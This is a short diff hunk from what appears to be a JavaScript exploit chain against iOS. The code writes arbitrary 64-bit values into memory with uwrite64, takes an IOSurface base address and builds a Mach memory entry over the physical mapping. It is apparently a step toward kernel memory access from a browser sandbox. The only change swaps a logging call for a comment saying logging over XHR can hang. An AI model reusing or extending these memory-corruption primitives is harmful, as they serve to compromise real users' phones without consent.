@@ -968,7 +968,7 @@
     }
     physical_mapping_address = IOSurfaceGetBaseAddress(surface);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3032610000n); // "CPM2a\0\0" — after GetBaseAddress
-    LOG("[+] physical_mapping_address: " + physical_mapping_address.hex());
+    // Skip LOG — XHR can hang
     let memory_object = new_bigint();
     let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
